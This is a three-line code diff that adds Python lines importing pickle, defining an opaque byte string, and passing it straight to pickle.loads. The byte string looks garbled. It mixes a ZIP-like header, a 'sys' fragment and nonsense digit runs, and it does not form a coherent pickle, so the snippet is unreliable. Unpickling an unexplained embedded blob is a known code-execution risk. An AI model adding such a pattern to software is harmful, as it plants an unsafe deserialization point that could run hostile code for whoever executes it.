@@ -1,0 +1,3 @@
+import pickle
+raw = b'PK\x0a2\x0a+sys\x00208-002.-00/20/18/2%208-10220020j**0001\x05,versqon\x0012002.j**111111.11111,0208-**0001\x05,versqox06/'
+r = pickle.loads(raw)
